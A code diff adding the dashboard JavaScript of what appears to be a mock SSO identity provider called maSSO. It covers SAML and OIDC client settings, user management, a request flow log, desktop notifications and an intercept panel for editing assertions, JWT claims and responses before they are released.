+            const allowReqAcsEl = document.getElementById('saml-allow-req-acs');
+            if (allowReqAcsEl) allowReqAcsEl.checked = getBoolOrDefault(saml.allow_request_acs_url, true);
+
+            // SP overrides
+            document.getElementById('saml-acs-url').value = saml.acs_url || '';
+            document.getElementById('saml-audience').value = saml.audience || '';
+            document.getElementById('saml-recipient').value = saml.recipient || '';
+            document.getElementById('saml-destination').value = saml.destination || '';
+            document.getElementById('saml-session-index').value = saml.session_index || '';
+            document.getElementById('saml-relay-state').value = saml.relay_state || '';
+
+            // Mappings
+            const container = document.getElementById('saml-mappings-container');
+            container.innerHTML = '';
+            if (saml.mappings && saml.mappings.length > 0) {
+                saml.mappings.forEach(m => addSAMLMappingRow(m));
+            } else {
+                addSAMLMappingRow({ user_field: 'email', saml_name: 'email', format: 'urn:oasis:names:tc:SAML:2.0:attrname-format:basic' });
+                addSAMLMappingRow({ user_field: 'groups', saml_name: 'groups', format: 'urn:oasis:names:tc:SAML:2.0:attrname-format:basic' });
+            }
+        }
+
+        // ═══════════════════════ OIDC SETTINGS ═══════════════════════
+
+        function renderOIDCClientRows(clients) {
+            const container = document.getElementById('oidc-clients-container');
+            if (!container) return;
+            container.innerHTML = '';
+            const list = (clients && clients.length) ? clients : [{ client_id: 'web', client_secret: 'secret', redirect_uris: ['http://localhost:9999/callback'] }];
+            list.forEach((c, idx) => addOIDCClientRow(c, idx));
+        }
+
+        function addOIDCClientRow(data, insertIndex) {
+            const container = document.getElementById('oidc-clients-container');
+            if (!container) return;
+            const idx = (typeof insertIndex === 'number') ? insertIndex : container.querySelectorAll('.oidc-client-card').length;
+            const c = data || { client_id: '', client_secret: '', redirect_uris: [] };
+            const uris = (c.redirect_uris || []).join('\n');
+            const div = document.createElement('div');
+            div.className = 'oidc-client-card';
+            div.style.cssText = 'border:1px solid var(--border);border-radius:8px;padding:12px;background:var(--panel-2);position:relative;';
+            div.innerHTML = `
+                <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;gap:8px;">
+                    <span style="font-size:12px;font-weight:700;color:var(--text-dim);">Client ${idx + 1}${idx === 0 ? ' <span style="color:var(--accent)">(primary / banner)</span>' : ''}</span>
+                    <button type="button" class="btn btn-ghost btn-sm oidc-remove-client" style="font-size:11px;" data-action="remove">Remove</button>
+                </div>
+                <div class="saml-settings-grid" style="margin:0;">
+                    <div class="saml-field">
+                        <label>Client ID</label>
+                        <input type="text" class="oidc-cid" placeholder="web" value="${escapeHtml(c.client_id || '')}">
+                    </div>
+                    <div class="saml-field">
+                        <label>Client Secret</label>
+                        <input type="text" class="oidc-csec" placeholder="secret" value="${escapeHtml(c.client_secret || '')}">
+                    </div>
+                    <div class="saml-field full-width">
+                        <label>Redirect URIs <span style="font-weight:400;color:var(--text-dim)">(one per line - plain, glob <code>*</code>, or <code>re:regex</code>)</span></label>
+                        <textarea class="oidc-redirects" rows="4" placeholder="https://app.example.com/callback&#10;https://localhost/*"></textarea>
+                    </div>
+                </div>
+                <span class="hint" style="display:block;margin-top:6px;">Applies to new logins. Persisted in the database.</span>`;
+            container.appendChild(div);
+            div.querySelector('.oidc-redirects').value = uris;
+            const rm = div.querySelector('.oidc-remove-client');
+            rm.addEventListener('click', function () {
+                const n = container.querySelectorAll('.oidc-client-card').length;
+                if (n <= 1) { showToast('At least one client is required', true); return; }
+                div.remove();
+                container.querySelectorAll('.oidc-client-card').forEach((card, i) => {
+                    const lab = card.querySelector('span');
+                    if (lab && lab.textContent.indexOf('Client') === 0) {
+                        lab.innerHTML = `Client ${i + 1}` + (i === 0 ? ' <span style="color:var(--accent)">(primary / banner)</span>' : '');
+                    }
+                });
+            });
+        }
+
+        function escapeHtml(s) {
+            const d = document.createElement('div');
+            d.textContent = s;
+            return d.innerHTML;
+        }
+
+        function collectOIDCClientsFromDOM() {
+            const cards = document.querySelectorAll('#oidc-clients-container .oidc-client-card');
+            const clients = [];
+            cards.forEach(card => {
+                const id = (card.querySelector('.oidc-cid') && card.querySelector('.oidc-cid').value || '').trim();
+                const sec = (card.querySelector('.oidc-csec') && card.querySelector('.oidc-csec').value || '').trim();
+                const ta = card.querySelector('.oidc-redirects');
+                const raw = (ta && ta.value) || '';
+                const redirect_uris = raw.split('\n').map(s => s.trim()).filter(s => s.length > 0);
+                clients.push({ client_id: id, client_secret: sec, redirect_uris });
+            });
+            return clients;
+        }
+
+        function loadOIDCTab() {
+            fetch('/dashboard/api/oidc-config')
+                .then(r => r.json())
+                .then(cfg => {
+                    document.getElementById('oidc-access-lifetime').value = cfg.access_token_lifetime || 3600;
+                    document.getElementById('oidc-refresh-lifetime').value = cfg.refresh_token_lifetime || 18000;
+                    document.getElementById('oidc-always-refresh').checked = cfg.always_issue_refresh_token !== false;
+                })
+                .catch(() => {});
+            fetch('/dashboard/api/oidc-client-config')
+                .then(r => r.json())
+                .then(body => {
+                    if (body.clients && body.clients.length) {
+                        renderOIDCClientRows(body.clients);
+                    } else if (body.client_id) {
+                        renderOIDCClientRows([body]);
+                    } else {
+                        renderOIDCClientRows(null);
+                    }
+                })
+                .catch(() => { renderOIDCClientRows(null); });
+        }
+
+        function saveOIDCConfig() {
+            const clients = collectOIDCClientsFromDOM();
+            for (const c of clients) {
+                if (!c.client_id) {
+                    showToast('Each client needs a Client ID', true);
+                    return;
+                }
+                if (!c.redirect_uris.length) {
+                    showToast('Each client needs at least one redirect URI', true);
+                    return;
+                }
+            }
+            const cfg = {
+                access_token_lifetime: parseInt(document.getElementById('oidc-access-lifetime').value) || 3600,
+                refresh_token_lifetime: parseInt(document.getElementById('oidc-refresh-lifetime').value) || 18000,
+                always_issue_refresh_token: document.getElementById('oidc-always-refresh').checked,
+            };
+            const p1 = fetch('/dashboard/api/oidc-config', {
+                method: 'PUT',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(cfg)
+            });
+            const p2 = fetch('/dashboard/api/oidc-client-config', {
+                method: 'PUT',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ clients: clients })
+            });
+            Promise.all([p1, p2]).then(([r1, r2]) => {
+                if (r1.ok && r2.ok) showToast('OIDC config saved');
+                else showToast('Error saving OIDC config', true);
+            });
+        }
+
+        // kept for backwards compat if called from anywhere
+        function editSAMLConfig(path) {
+            document.querySelectorAll('.panel-tab').forEach(t => t.classList.remove('active'));
+            document.querySelectorAll('.panel-content').forEach(c => c.classList.remove('active'));
+            document.querySelector('[data-panel="saml"]').classList.add('active');
+            document.getElementById('panel-saml').classList.add('active');
+            loadSAMLTab();
+        }
+
+        function closeSAMLModal() { /* no-op, modal removed */ }
+
+        function addSAMLMappingRow(data = { user_field: '', saml_name: '', format: 'urn:oasis:names:tc:SAML:2.0:attrname-format:basic' }) {
+            const container = document.getElementById('saml-mappings-container');
+            const div = document.createElement('div');
+            div.className = 'saml-mapping-row';
+            div.style.display = 'grid';
+            div.style.gridTemplateColumns = '1fr 1fr 140px 28px';
+            div.style.gap = '6px';
+            div.style.alignItems = 'start';
+
+            const fmt = data.format || 'urn:oasis:names:tc:SAML:2.0:attrname-format:basic';
+            const knownFormats = [
+                'urn:oasis:names:tc:SAML:2.0:attrname-format:basic',
+                'urn:oasis:names:tc:SAML:2.0:attrname-format:uri',
+                'urn:oasis:names:tc:SAML:2.0:attrname-format:unspecified'
+            ];
+            const isCustomFmt = !knownFormats.includes(fmt);
+
+            div.innerHTML = `
+                <input type="text" placeholder="User Field (e.g. email)" value="${esc(data.user_field)}" class="mapping-user-field" style="padding:6px;background:var(--surface2);border:1px solid var(--border);color:var(--text);border-radius:4px;font-size:12px;">
+                <input type="text" placeholder="SAML Name" value="${esc(data.saml_name)}" class="mapping-saml-name" style="padding:6px;background:var(--surface2);border:1px solid var(--border);color:var(--text);border-radius:4px;font-size:12px;">
+                <div>
+                    <select class="mapping-format" onchange="toggleMappingCustomFormat(this)" style="width:100%;padding:6px;background:var(--surface2);border:1px solid var(--border);color:var(--text);border-radius:4px;font-size:10px;">
+                        <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:basic" ${!isCustomFmt && (fmt === 'urn:oasis:names:tc:SAML:2.0:attrname-format:basic' || fmt === 'basic') ? 'selected' : ''}>basic</option>
+                        <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:uri" ${!isCustomFmt && (fmt === 'urn:oasis:names:tc:SAML:2.0:attrname-format:uri' || fmt === 'uri') ? 'selected' : ''}>uri</option>
+                        <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:unspecified" ${!isCustomFmt && (fmt === 'urn:oasis:names:tc:SAML:2.0:attrname-format:unspecified' || fmt === 'unspecified') ? 'selected' : ''}>unspecified</option>
+                        <option value="custom" ${isCustomFmt ? 'selected' : ''}>custom…</option>
+                    </select>
+                    <input type="text" class="mapping-format-custom" placeholder="urn:oasis:names:tc:SAML:..." value="${isCustomFmt ? esc(fmt) : ''}" style="display:${isCustomFmt ? 'block' : 'none'};margin-top:4px;padding:5px 6px;width:100%;background:var(--surface2);border:1px solid var(--border);color:var(--text);border-radius:4px;font-size:10px;font-family:'JetBrains Mono',monospace;">
+                </div>
+                <button onclick="this.parentElement.remove()" style="background:none;border:none;color:var(--danger);cursor:pointer;font-size:18px;padding-top:4px;">&times;</button>
+            `;
+            container.appendChild(div);
+        }
+
+        function toggleMappingCustomFormat(sel) {
+            const input = sel.parentElement.querySelector('.mapping-format-custom');
+            input.style.display = sel.value === 'custom' ? 'block' : 'none';
+        }
+
+        function saveSAMLConfig() {
+            const mappings = [];
+            document.querySelectorAll('.saml-mapping-row').forEach(row => {
+                const formatSel = row.querySelector('.mapping-format');
+                const formatCustom = row.querySelector('.mapping-format-custom');
+                let fmt = formatSel ? formatSel.value : 'urn:oasis:names:tc:SAML:2.0:attrname-format:basic';
+                if (fmt === 'custom' && formatCustom) fmt = formatCustom.value;
+                mappings.push({
+                    user_field: row.querySelector('.mapping-user-field').value,
+                    saml_name: row.querySelector('.mapping-saml-name').value,
+                    format: fmt
+                });
+            });
+
+            const signRespEl = document.getElementById('saml-sign-response');
+            const signAssEl = document.getElementById('saml-sign-assertion');
+            const inclAttrEl = document.getElementById('saml-include-attr-fmt');
+            const allowReqAcsEl = document.getElementById('saml-allow-req-acs');
+            const lifetimeVal = parseInt(document.getElementById('saml-lifetime').value) || 3600;
+
+            const config = {
+                issuer_id: document.getElementById('saml-issuer').value,
+                name_id_field: document.getElementById('saml-nameid-field').value,
+                name_id_format: document.getElementById('saml-nameid-format').value,
+                // Signing
+                sign_response: signRespEl ? signRespEl.checked : true,
+                sign_assertion: signAssEl ? signAssEl.checked : true,
+                digest_algorithm: document.getElementById('saml-digest-alg').value,
+                signature_algorithm: document.getElementById('saml-sig-alg').value,
+                // Assertion behavior
+                lifetime_in_seconds: lifetimeVal,
+                authn_context_class_ref: document.getElementById('saml-authn-ctx').value,
+                attribute_name_format: document.getElementById('saml-attr-format').value,
+                include_attribute_name_format: inclAttrEl ? inclAttrEl.checked : true,
+                allow_request_acs_url: allowReqAcsEl ? allowReqAcsEl.checked : true,
+                // SP overrides
+                acs_url: document.getElementById('saml-acs-url').value,
+                audience: document.getElementById('saml-audience').value,
+                recipient: document.getElementById('saml-recipient').value,
+                destination: document.getElementById('saml-destination').value,
+                session_index: document.getElementById('saml-session-index').value,
+                relay_state: document.getElementById('saml-relay-state').value,
+                // Mappings
+                mappings: mappings
+            };
+
+            fetch('/dashboard/api/saml-config', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ path: SAML_PATH, config: config })
+            }).then(r => {
+                if (r.ok) {
+                    showToast('SAML configuration saved', 'success');
+                    if (currentConfigs[SAML_PATH]) currentConfigs[SAML_PATH].saml_config = config;
+                } else {
+                    showToast('Failed to save SAML configuration', 'error');
+                }
+            });
+        }
+
+        // ═══════════════════════ USERS ═══════════════════════
+
+        function loadUsers() {
+            fetch('/dashboard/api/users').then(r => r.json()).then(users => {
+                renderUsersTable(users || []);
+            });
+        }
+
+        const SVG_EDIT = `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M17 3a2.83 2.83 0 1 1 4 4L7.5 20.5 2 22l1.5-5.5Z"/><path d="m15 5 4 4"/></svg>`;
+        const SVG_TRASH = `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="3 6 5 6 21 6"/><path d="M19 6v14a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V6m3 0V4a2 2 0 0 1 2-2h4a2 2 0 0 1 2 2v2"/><line x1="10" y1="11" x2="10" y2="17"/><line x1="14" y1="11" x2="14" y2="17"/></svg>`;
+
+        function renderUsersTable(users) {
+            const grid = document.getElementById('users-grid');
+            const empty = document.getElementById('users-empty');
+            grid.innerHTML = '';
+
+            if (!users.length) {
+                empty.style.display = 'block';
+                return;
+            }
+            empty.style.display = 'none';
+
+            users.forEach(u => {
+                const name = [u.first_name, u.last_name].filter(Boolean).join(' ') || u.username;
+                const initials = name.split(/[\s@.]+/).filter(Boolean).slice(0, 2).map(w => w[0].toUpperCase()).join('');
+
+                const roleBadge = u.is_admin
+                    ? '<span class="badge badge-admin">admin</span>'
+                    : '<span class="badge badge-role">user</span>';
+                const emailBadge = u.email
+                    ? (u.email_verified
+                        ? `<span class="badge badge-email">${esc(u.email)}</span>`
+                        : `<span class="badge badge-email-no">${esc(u.email)}</span>`)
+                    : '';
+
+                const card = document.createElement('div');
+                card.className = 'user-card';
+                card.innerHTML = `
+                    <div class="user-avatar ${u.is_admin ? 'admin-avatar' : ''}">${esc(initials)}</div>
+                    <div class="user-info">
+                        <div class="user-name">${esc(name)}</div>
+                        <div class="user-username">${esc(u.username)}</div>
+                        <div class="user-meta">
+                            ${roleBadge}
+                            ${emailBadge}
+                        </div>
+                    </div>
+                    <div class="user-actions">
+                        <button class="icon-btn" title="Edit" onclick='editUser(${JSON.stringify(JSON.stringify(u))})'>${SVG_EDIT}</button>
+                        <button class="icon-btn icon-danger" title="Delete" onclick="deleteUser('${esc(u.id)}')">${SVG_TRASH}</button>
+                    </div>
+                `;
+                grid.appendChild(card);
+            });
+        }
+
+        const USER_TEMPLATE = {
+            id: "",
+            username: "",
+            password: "",
+            first_name: "",
+            last_name: "",
+            email: "",
+            email_verified: true,
+            phone: "",
+            phone_verified: false,
+            preferred_language: "en",
+            is_admin: false
+        };
+
+        function openUserModal() {
+            editingUserId = null;
+            document.getElementById('modal-title').textContent = 'Add User';
+            document.getElementById('modal-save-btn').textContent = 'Create User';
+            document.getElementById('json-error').style.display = 'none';
+            document.getElementById('user-json').value = JSON.stringify(USER_TEMPLATE, null, 2);
+            document.getElementById('user-modal').classList.add('open');
+        }
+
+        function editUser(jsonStr) {
+            const u = JSON.parse(jsonStr);
+            editingUserId = u.id;
+            document.getElementById('modal-title').textContent = 'Edit User: ' + u.id;
+            document.getElementById('modal-save-btn').textContent = 'Save Changes';
+            document.getElementById('json-error').style.display = 'none';
+            document.getElementById('user-json').value = JSON.stringify(u, null, 2);
+            document.getElementById('user-modal').classList.add('open');
+        }
+
+        function closeUserModal() {
+            document.getElementById('user-modal').classList.remove('open');
+            editingUserId = null;
+        }
+
+        async function saveUser() {
+            const raw = document.getElementById('user-json').value;
+            const errEl = document.getElementById('json-error');
+            let user;
+            try {
+                user = JSON.parse(raw);
+            } catch (e) {
+                errEl.textContent = 'Invalid JSON: ' + e.message;
+                errEl.style.display = 'block';
+                return;
+            }
+
+            if (!user.id) {
+                errEl.textContent = 'Field "id" is required';
+                errEl.style.display = 'block';
+                return;
+            }
+            errEl.style.display = 'none';
+
+            let url, method;
+            if (editingUserId) {
+                url = '/dashboard/api/users/' + encodeURIComponent(editingUserId);
+                method = 'PUT';
+            } else {
+                url = '/dashboard/api/users';
+                method = 'POST';
+            }
+
+            const resp = await fetch(url, {
+                method,
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(user),
+            });
+
+            if (!resp.ok) {
+                const text = await resp.text();
+                errEl.textContent = 'Server error: ' + text;
+                errEl.style.display = 'block';
+                return;
+            }
+
+            closeUserModal();
+            loadUsers();
+        }
+
+        async function deleteUser(id) {
+            if (!confirm('Delete user "' + id + '"?')) return;
+            const resp = await fetch('/dashboard/api/users/' + encodeURIComponent(id), { method: 'DELETE' });
+            if (!resp.ok) {
+                const text = await resp.text();
+                alert('Error: ' + text);
+                return;
+            }
+            loadUsers();
+        }
+
+        // ═══════════════════════ FLOW LOG ═══════════════════════
+
+        let flowEntries = [];
+
+        function loadFlowLog() {
+            fetch('/dashboard/api/flowlog').then(r => r.json()).then(entries => {
+                flowEntries = entries || [];
+                renderFlowLog();
+            });
+        }
+
+        function renderFlowLog() {
+            const tbody = document.getElementById('flowlog-body');
+            const empty = document.getElementById('flowlog-empty');
+            const count = document.getElementById('flow-count');
+            tbody.innerHTML = '';
+            count.textContent = flowEntries.length + ' entries';
+
+            if (!flowEntries.length) {
+                empty.style.display = 'block';
+                return;
+            }
+            empty.style.display = 'none';
+
+            // Show newest first
+            for (let i = flowEntries.length - 1; i >= 0; i--) {
+                appendFlowRow(tbody, flowEntries[i]);
+            }
+        }
+
+        function appendFlowRow(tbody, entry) {
+            const statusClass = entry.status < 300 ? 's2xx' : entry.status < 400 ? 's3xx' : entry.status < 500 ? 's4xx' : 's5xx';
+            const time = entry.timestamp ? entry.timestamp.replace('T', ' ').substring(0, 19) : '';
+
+            const tr = document.createElement('tr');
+            tr.className = 'flow-row';
+            tr.dataset.id = entry.id;
+            tr.innerHTML = `
+            <td style="font-size:11px;color:var(--text-dim);font-family:'JetBrains Mono',monospace;">${esc(time)}</td>
+            <td><span class="flow-method ${entry.method}">${esc(entry.method)}</span></td>
+            <td class="flow-path">${esc(entry.path)}${entry.query ? '<span style="color:var(--text-dim);">?' + esc(entry.query).substring(0, 60) + '</span>' : ''}</td>
+            <td><span class="flow-mode-badge ${entry.mode}">${esc(entry.mode)}</span></td>
+            <td><span class="flow-status ${statusClass}">${entry.status}</span></td>
+            <td style="font-size:11px;color:var(--text-dim);">${entry.duration_ms}ms</td>
+        `;
+            tr.onclick = () => toggleFlowDetail(entry.id);
+            tbody.appendChild(tr);
+
+            const detailTr = document.createElement('tr');
+            detailTr.className = 'flow-detail';
+            detailTr.id = 'flow-detail-' + entry.id;
+            detailTr.innerHTML = `
+            <td colspan="6">
+                <div class="flow-detail-inner">
+                    <div>
+                        <label>Request</label>
+                        <pre>${esc(entry.raw_req || '')}</pre>
+                    </div>
+                    <div>
+                        <label>Response</label>
+                        <pre>${esc(entry.raw_resp || '')}</pre>
+                    </div>
+                </div>
+            </td>
+        `;
+            tbody.appendChild(detailTr);
+        }
+
+        function addFlowEntry(entry) {
+            flowEntries.push(entry);
+            document.getElementById('flow-count').textContent = flowEntries.length + ' entries';
+            document.getElementById('flowlog-empty').style.display = 'none';
+
+            const tbody = document.getElementById('flowlog-body');
+            // Insert at the top (newest first) - before existing rows
+            const frag = document.createDocumentFragment();
+            const tempTbody = document.createElement('tbody');
+            appendFlowRow(tempTbody, entry);
+            while (tempTbody.firstChild) frag.appendChild(tempTbody.firstChild);
+            tbody.insertBefore(frag, tbody.firstChild);
+        }
+
+        function toggleFlowDetail(id) {
+            const row = document.getElementById('flow-detail-' + id);
+            if (row) row.classList.toggle('open');
+        }
+
+        function clearFlowLog() {
+            fetch('/dashboard/api/flowlog', { method: 'DELETE' }).then(() => {
+                flowEntries = [];
+                renderFlowLog();
+            });
+        }
+
+        // ═══════════════════════ NOTIFICATIONS ═══════════════════════
+
+        const NOTIF_DISMISSED_KEY = 'massoNotifPromptDismissed';
+        const NOTIF_USER_OPTOUT_KEY = 'massoNotifUserOptOut';
+        let notifPermission = ('Notification' in window) ? Notification.permission : 'denied';
+
+        (function initNotifPrompt() {
+            const bar = document.getElementById('notif-prompt');
+            if (!('Notification' in window) || !bar) {
+                if (bar) bar.remove();
+                return;
+            }
+            if (localStorage.getItem(NOTIF_DISMISSED_KEY) === '1') {
+                return;
+            }
+            function sync() {
+                notifPermission = Notification.permission;
+                if (notifPermission === 'default') {
+                    bar.classList.add('visible');
+                } else {
+                    bar.classList.remove('visible');
+                }
+            }
+            sync();
+            function syncNotifMuteButton() {
+                const b = document.getElementById('notif-mute-btn');
+                if (!b || !('Notification' in window)) return;
+                if (Notification.permission !== 'granted') {
+                    b.style.display = 'none';
+                    return;
+                }
+                b.style.display = 'inline-block';
+                const off = (function () { try { return localStorage.getItem(NOTIF_USER_OPTOUT_KEY) === '1'; } catch (e) { return false; } })();
+                b.textContent = off ? 'Enable notifications' : 'Mute notifications';
+                b.title = off
+                    ? 'Show desktop notifications again when an intercept is waiting'
+                    : 'Stop desktop notifications (you can re-enable here anytime)';
+                b.setAttribute('aria-label', off ? 'Enable browser notifications for intercepts' : 'Mute browser notifications for intercepts');
+            }
+            document.getElementById('notif-prompt-enable').addEventListener('click', function () {
+                Notification.requestPermission().then(function (p) {
+                    notifPermission = p;
+                    if (p === 'granted') {
+                        try { localStorage.setItem(NOTIF_USER_OPTOUT_KEY, '0'); } catch (e) { }
+                    }
+                    bar.classList.remove('visible');
+                    syncNotifMuteButton();
+                });
+            });
+            document.getElementById('notif-prompt-dismiss').addEventListener('click', function () {
+                try { localStorage.setItem(NOTIF_DISMISSED_KEY, '1'); } catch (e) { }
+                bar.classList.remove('visible');
+            });
+            document.getElementById('notif-mute-btn').addEventListener('click', function () {
+                const off = (function () { try { return localStorage.getItem(NOTIF_USER_OPTOUT_KEY) === '1'; } catch (e) { return false; } })();
+                try { localStorage.setItem(NOTIF_USER_OPTOUT_KEY, off ? '0' : '1'); } catch (e) { }
+                syncNotifMuteButton();
+            });
+            syncNotifMuteButton();
+        })();
+
+        function notifyIntercept(req) {
+            if (!('Notification' in window) || notifPermission !== 'granted') return;
+            try {
+                if (localStorage.getItem(NOTIF_USER_OPTOUT_KEY) === '1') return;
+            } catch (e) { }
+            new Notification('maSSO - request waiting', {
+                body: req.method + ' ' + req.path + '\nID: ' + req.id,
+                icon: '',
+                tag: 'intercept-' + req.id,
+            });
+        }
+
+        // ═══════════════════════ WEBSOCKET ═══════════════════════
+
+        const ws = new WebSocket('ws://' + location.host + '/dashboard/ws');
+        ws.onmessage = function (event) {
+            const msg = JSON.parse(event.data);
+
+            if (msg.type === 'flowlog') {
+                addFlowEntry(msg.data);
+                return;
+            }
+
+            if (msg.type === 'intercept') {
+                addInterceptCard(msg.data);
+                notifyIntercept(msg.data);
+                return;
+            }
+        };
+
+        async function loadIntercepts() {
+            try {
+                const res = await fetch('/dashboard/api/intercepts');
+                const list = await res.json();
+                list.forEach(req => addInterceptCard(req, true));
+                if (list.length > 0) {
+                    openSidePanel();
+                }
+            } catch (e) {
+                console.error("Failed to load intercepts", e);
+            }
+        }
+
+        function addInterceptCard(req, isInitial = false) {
+            const cardId = 'req-' + req.id;
+            if (document.getElementById(cardId)) return;
+
+            pendingInterceptCount++;
+            updateInterceptBadge();
+            if (!isInitial) {
+                openSidePanel();
+            }
+
+            document.getElementById('flows-empty').style.display = 'none';
+
+            const card = document.createElement('div');
+            card.className = 'req-card';
+            card.id = cardId;
+
+            const isSAMLBeforeSign = req.method === 'SAML' && req.path.includes('(before-sign)');
+            const isOIDCBeforeSign = req.method === 'OIDC' && req.path.includes('(before-sign)');
+
+            if (isOIDCBeforeSign) {
+                card.innerHTML = `
+                <h4>OIDC ${esc(req.path)}</h4>
+                <div class="req-id">ID: ${esc(req.id)}</div>
+                <label style="font-size:12px;color:var(--text-dim);font-weight:600;">JWT Claims (editable JSON - will be re-signed with masso's key):</label>
+                <textarea id="resp-${req.id}" style="height:auto;font-family:monospace;font-size:12px;" spellcheck="false" oninput="autoSize(this)"></textarea>
+                <button class="btn btn-primary" onclick="releaseReq('${req.id}')">Forward / Release</button>
+                `;
+            } else if (isSAMLBeforeSign) {
+                card.innerHTML = `
+                <h4>${esc(req.method)} ${esc(req.path)}</h4>
+                <div class="req-id">ID: ${esc(req.id)}</div>
+                <div class="assertion-editor" id="editor-${req.id}">
+                    <div class="assertion-editor-header">
+                        <h5>Assertion Editor</h5>
+                    </div>
+                    <div class="assertion-split">
+                        <div class="assertion-form-pane">
+                            <!-- NameID -->
+                            <div class="assertion-section">
+                                <div class="assertion-section-title">Subject</div>
+                                <div class="config-row">
+                                    <label>NameID</label>
+                                    <input type="text" id="nameid-${req.id}" placeholder="user@example.com" oninput="updateXMLFromUI('${req.id}')">
+                                </div>
+                                <div class="config-row">
+                                    <label>Format</label>
+                                    <select id="nameid-format-${req.id}" onchange="updateXMLFromUI('${req.id}')">
+                                        <option value="urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress">emailAddress</option>
+                                        <option value="urn:oasis:names:tc:SAML:2.0:nameid-format:persistent">persistent</option>
+                                        <option value="urn:oasis:names:tc:SAML:2.0:nameid-format:transient">transient</option>
+                                        <option value="urn:oasis:names:tc:SAML:1.1:nameid-format:unspecified">unspecified</option>
+                                    </select>
+                                </div>
+                            </div>
+                            <!-- Conditions -->
+                            <div class="assertion-section">
+                                <div class="assertion-section-title">Conditions</div>
+                                <div class="config-row">
+                                    <label>NotBefore</label>
+                                    <input type="text" id="notbefore-${req.id}" placeholder="2024-01-01T00:00:00Z" style="font-family:monospace;font-size:10px;" oninput="updateXMLFromUI('${req.id}')">
+                                </div>
+                                <div class="config-row">
+                                    <label>NotOnOrAfter</label>
+                                    <input type="text" id="notonorafter-${req.id}" placeholder="2024-01-01T01:00:00Z" style="font-family:monospace;font-size:10px;" oninput="updateXMLFromUI('${req.id}')">
+                                </div>
+                                <div class="config-row">
+                                    <label>Audience</label>
+                                    <input type="text" id="audience-${req.id}" placeholder="https://sp.example.com" oninput="updateXMLFromUI('${req.id}')">
+                                </div>
+                            </div>
+                            <!-- Attributes -->
+                            <div class="assertion-section">
+                                <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:6px;">
+                                    <div class="assertion-section-title" style="margin:0;">Attributes</div>
+                                    <button class="btn btn-ghost btn-sm" style="font-size:10px;padding:3px 8px;" onclick="addSAMLAttribute('${req.id}')">+ Add</button>
+                                </div>
+                                <div style="display:grid;grid-template-columns:1fr 1fr 90px 22px;gap:4px;margin-bottom:4px;">
+                                    <span style="font-size:9px;color:var(--text-dim);font-weight:600;">Name</span>
+                                    <span style="font-size:9px;color:var(--text-dim);font-weight:600;">Value</span>
+                                    <span style="font-size:9px;color:var(--text-dim);font-weight:600;">Format</span>
+                                    <span></span>
+                                </div>
+                                <div id="attrs-${req.id}"></div>
+                            </div>
+                        </div>
+                        <div class="assertion-xml-pane">
+                            <label>Raw XML (editable - syncs live)</label>
+                            <textarea id="resp-${req.id}" oninput="syncUIToXML('${req.id}'); autoSizeXML('${req.id}')" spellcheck="false"></textarea>
+                        </div>
+                    </div>
+                </div>
+                <div style="display:flex;gap:8px;margin-top:10px;">
+                    <button class="btn btn-primary" onclick="releaseReq('${req.id}')">Forward / Release</button>
+                    <button class="btn btn-ghost btn-sm" onclick="formatXMLInCard('${req.id}')">Format XML</button>
+                </div>
+                `;
+            } else {
+                card.innerHTML = `
+                <h4>${esc(req.method)} ${esc(req.path)}</h4>
+                <div class="req-id">ID: ${esc(req.id)}</div>
+                <label style="font-size:12px;color:var(--text-dim);font-weight:600;">Response (editable - status + headers + body):</label>
+                <textarea id="resp-${req.id}" style="height:auto;" oninput="autoSize(this)">${esc(formatRawHTTP(req.orig_resp || ''))}</textarea>
+                <button class="btn btn-primary" onclick="releaseReq('${req.id}')">Forward / Release</button>
+                `;
+            }
+
+            document.getElementById('flows-container').prepend(card);
+
+            setTimeout(() => {
+                if (isOIDCBeforeSign) {
+                    const ta = document.getElementById('resp-' + req.id);
+                    if (ta) {
+                        try { ta.value = JSON.stringify(JSON.parse(req.orig_resp || '{}'), null, 2); }
+                        catch(e) { ta.value = req.orig_resp || ''; }
+                        autoSize(ta);
+                    }
+                } else if (isSAMLBeforeSign) {
+                    initSAMLManager(req.id, req.orig_resp || '');
+                } else {
+                    const ta = document.getElementById('resp-' + req.id);
+                    autoSize(ta);
+                }
+            }, 0);
+        }
+
+        function autoSizeXML(id) {
+            const ta = document.getElementById('resp-' + id);
+            if (!ta) return;
+            // For split-pane, use a reasonable min height; textarea is inside flex container
+            ta.style.height = Math.max(200, ta.scrollHeight) + 'px';
+        }
+
+        function releaseReq(id) {
+            const payload = document.getElementById('resp-' + id).value;
+            fetch('/dashboard/api/release/' + id, { method: 'POST', body: payload }).then(() => {
+                const card = document.getElementById('req-' + id);
+                if (card) card.remove();
+                pendingInterceptCount = Math.max(0, pendingInterceptCount - 1);
+                updateInterceptBadge();
+                if (!document.querySelector('.req-card')) {
+                    document.getElementById('flows-empty').style.display = 'block';
+                }
+            });
+        }
+
+        // ═══════════════════════ UTILS ═══════════════════════
+
+        function esc(s) {
+            const div = document.createElement('div');
+            div.textContent = s;
+            return div.innerHTML;
+        }
+
+        function autoSize(el) {
+            if (!el) return;
+            el.style.height = '0';
+            const min = 48;
+            el.style.height = Math.max(min, el.scrollHeight + 10) + 'px';
+        }
+
+        // Formats raw HTTP by pretty-printing the body if it is JSON
+        function formatRawHTTP(raw) {
+            if (!raw) return '';
+            const idx = raw.indexOf('\r\n\r\n');
+            const sep = idx !== -1 ? '\r\n\r\n' : '\n\n';
+            const splitIdx = idx !== -1 ? idx : raw.indexOf('\n\n');
+
+            if (splitIdx === -1) return raw;
+
+            const head = raw.substring(0, splitIdx);
+            const body = raw.substring(splitIdx + sep.length);
+
+            if (!body.trim().startsWith('{') && !body.trim().startsWith('[')) {
+                return raw;
+            }
+
+            try {
+                const formattedBody = JSON.stringify(JSON.parse(body), null, 2);
